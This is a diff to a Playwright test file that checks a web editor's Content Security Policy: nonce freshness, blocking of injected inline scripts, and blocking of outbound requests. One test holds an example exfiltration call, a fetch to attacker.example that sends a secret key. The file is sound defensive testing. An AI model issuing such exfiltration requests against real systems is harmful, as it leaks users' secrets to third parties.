@@ -1,14 +1,16 @@
 import { test, expect } from "@playwright/test";
+import { EDITOR_PATH, mockTemplate } from "./backend";
 
 test.beforeEach(async ({ page }) => {
-  await page.route("**/tree", (route) => route.fulfill({ json: [] }));
-  await page.route("**/elements", (route) => route.fulfill({ json: [] }));
+  await mockTemplate(page);
+  await page.route("**/templates/t1/tree", (route) => route.fulfill({ json: [] }));
+  await page.route("**/templates/t1/elements", (route) => route.fulfill({ json: [] }));
 });
 
 test("pages carry a nonce-based CSP with a fresh nonce per request", async ({ page }) => {
   const nonces: string[] = [];
   for (let i = 0; i < 2; i++) {
-    const response = await page.goto("/");
+    const response = await page.goto(EDITOR_PATH);
     const policy = response?.headers()["content-security-policy"] ?? "";
     expect(policy).toContain("'strict-dynamic'");
     expect(policy).toContain("frame-ancestors 'none'");
@@ -22,7 +24,7 @@ test("pages carry a nonce-based CSP with a fresh nonce per request", async ({ pa
 });
 
 test("an injected inline script does not run", async ({ page }) => {
-  await page.goto("/");
+  await page.goto(EDITOR_PATH);
   await expect(page.getByLabel("Message")).toBeVisible();
 
   const result = await page.evaluate(
@@ -53,7 +55,7 @@ test("the page cannot send data to an unknown host", async ({ page }) => {
     reachedAttacker = true;
     return route.fulfill({ body: "ok" });
   });
-  await page.goto("/");
+  await page.goto(EDITOR_PATH);
 
   const outcome = await page.evaluate(() =>
     fetch("https://attacker.example/steal?key=secret").then(
